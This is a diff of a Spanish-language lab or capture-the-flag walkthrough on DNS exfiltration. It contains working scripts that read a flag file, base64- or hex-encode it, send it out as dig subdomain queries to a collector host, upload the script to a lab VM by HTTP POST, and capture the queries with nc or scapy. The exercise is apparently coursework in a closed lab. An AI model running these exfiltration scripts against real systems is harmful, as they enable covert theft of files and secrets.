@@ -207,8 +207,104 @@ httpx -m POST -d user 'darleen' -d script "$(base64 ex.sh)" http://10.168.192.7:
 > en Kali (el tip de la consigna) para confirmar que el script arma bien las queries antes de
 > subirlo a la VM.
 
-En vez de `tcpdump` + unir los fragmentos hex a mano, un script con `scapy` escucha, junta las
-queries en orden y decodifica solo:
+El flag suele entrar entero en una sola etiqueta DNS (límite 63 caracteres), así que no hace
+falta fragmentarlo: un solo `dig` con el flag en base64 como subdominio alcanza. Un solo script
+levanta el listener, sube y ejecuta `ex.sh` en la VM, y decodifica solo lo que capturó:
+
+**Paso 0 — probar local primero** (como pide el tip de la consigna):
+
+```bash
+cat > /tmp/g2_flagcom_local_test.sh << 'EOF'
+#!/bin/bash
+set -e
+echo -n "TEST-FLAG-12345" > /tmp/prueba_flag
+
+: > /tmp/dns_capture_test.txt
+sudo nc -lvnup 53 >> /tmp/dns_capture_test.txt 2>&1 &
+NC_PID=$!
+sleep 1
+
+FLAG=$(cat /tmp/prueba_flag | base64 | tr -d '=\n')
+dig @127.0.0.1 "${FLAG}.exfil.test" >/dev/null 2>&1 || true
+
+sleep 1
+sudo kill "$NC_PID" 2>/dev/null || true
+sleep 1
+
+B64=$(grep -oE '[A-Za-z0-9+/=]+\.exfil\.test' /tmp/dns_capture_test.txt | head -1 | sed 's/\.exfil\.test$//')
+if [ -z "$B64" ]; then
+  echo "No encontre la query -- revisar a mano:"
+  cat /tmp/dns_capture_test.txt
+  exit 1
+fi
+echo "Capturado: $B64"
+echo "Decodificado:"
+echo "$B64" | base64 -d
+echo
+EOF
+chmod +x /tmp/g2_flagcom_local_test.sh
+/tmp/g2_flagcom_local_test.sh
+```
+
+Si eso imprime `TEST-FLAG-12345`, el mecanismo anda — pasar al real contra la VM:
+
+```bash
+cat > /tmp/g2_flagcom.sh << 'EOF'
+#!/bin/bash
+set -e
+sudo -v
+
+: > /tmp/dns_capture.txt
+sudo nc -lvnup 53 >> /tmp/dns_capture.txt 2>&1 &
+NC_PID=$!
+sleep 1
+
+cat > ex.sh << 'SCRIPT'
+#!/bin/sh
+FLAG=$(cat /home/eve/eve_flag | base64 | tr -d '=\n')
+dig @10.168.192.2 "${FLAG}.exfil.com"
+SCRIPT
+chmod +x ex.sh
+
+httpx -m POST -d user 'eve' -d script "$(base64 -w0 ex.sh)" http://10.168.192.7:80
+
+sleep 3
+sudo kill "$NC_PID" 2>/dev/null || true
+sleep 1
+
+B64=$(grep -oE '[A-Za-z0-9+/=]+\.exfil\.com' /tmp/dns_capture.txt | head -1 | sed 's/\.exfil\.com$//')
+if [ -z "$B64" ]; then
+  echo "No encontre la query en /tmp/dns_capture.txt -- revisar a mano:"
+  cat /tmp/dns_capture.txt
+  exit 1
+fi
+echo "Capturado: $B64"
+echo "Decodificado:"
+echo "$B64" | base64 -d
+echo
+EOF
+chmod +x /tmp/g2_flagcom.sh
+/tmp/g2_flagcom.sh
+```
+
+> `sudo -v` al principio pide la contraseña una sola vez (para que `sudo nc` de fondo y `sudo kill`
+> no se cuelguen esperando input). Si el `grep` no encuentra nada, revisar `/tmp/dns_capture.txt`
+> a mano — puede que `nc` haya mostrado la query con otro formato de línea.
+>
+> Igual que en el ejercicio 3: si el scenario viene de un soft lockup / recién reiniciado, puede
+> fallar con timeout sin que sea culpa del script — reintentar o esperar a que la VM se estabilice.
+
+> **Alternativa si el flag no entra en una sola etiqueta** (más de ~63 caracteres en base64): hay
+> un script con `scapy` que fragmenta en varias queries con sufijo `.tmp` y las reordena
+> automáticamente — ver el ejercicio 6 (Chop Chop) más abajo, que ya resuelve ese caso.
+
+---
+
+## 6. Chop Chop (igual, con más datos por query)
+
+Acá el flag no entra en una sola etiqueta DNS, así que hay que fragmentarlo en varias queries con
+sufijo `.tmp` y reordenarlas — un script con `scapy` hace todo eso solo (junta los labels antes
+del `.tmp` de cada query, sin importar si vienen en uno o dos fragmentos, y decodifica):
 
 ```bash
 cat > /tmp/g2_dns_capture.py << 'EOF'
@@ -240,53 +336,6 @@ sudo python3 /tmp/g2_dns_capture.py
 ```
 
 Si falta `scapy`: `sudo apt install -y python3-scapy`.
-
-```bash
-cat > ex.sh << 'EOF'
-#!/usr/bin/env bash
-KALI_IP="10.168.192.2"
-KALI_PORT=53
-
-ENC=$(hexdump -ve '1/1 "%02x"' /home/eve/eve_flag)
-
-echo "$ENC" | fold -w 50 | while read -r PART; do
-  dig +notcp +nosearch +retry=0 +time=1 @"$KALI_IP" -p "$KALI_PORT" "${PART}.tmp." A >/dev/null 2>&1
-done
-EOF
-chmod +x ex.sh
-```
-
-**Paso 0 — probar local antes de subir** (como dice el tip de la consigna): corré `ex.sh` directo
-en Kali contra vos mismo, apuntando a un archivo de prueba en vez de `/home/eve/eve_flag`, con el
-capturador ya escuchando en otra terminal:
-
-```bash
-echo "test de prueba local" > /tmp/prueba_flag
-sed "s#/home/eve/eve_flag#/tmp/prueba_flag#" ex.sh > ex_local_test.sh
-chmod +x ex_local_test.sh
-./ex_local_test.sh
-```
-
-Si en la terminal del capturador ves las queries (`query: ...tmp.`) y al final decodifica
-`test de prueba local`, el script funciona — recién ahí subilo real a la VM:
-
-```bash
-httpx -m POST -d user 'eve' -d script "$(base64 -w0 ex.sh)" http://10.168.192.7:80
-```
-
-> Igual que en el ejercicio 3: si el scenario viene de un soft lockup / recién reiniciado, puede
-> fallar con timeout sin que sea culpa del script — reintentar o esperar a que la VM se estabilice.
-
----
-
-## 6. Chop Chop (igual, con más datos por query)
-
-Mismo script que el ejercicio 5 (ya junta todos los labels antes del `.tmp`, sin importar si
-vienen en uno o dos):
-
-```bash
-sudo python3 /tmp/g2_dns_capture.py
-```
 
 ```bash
 cat > ex.sh << 'EOF'
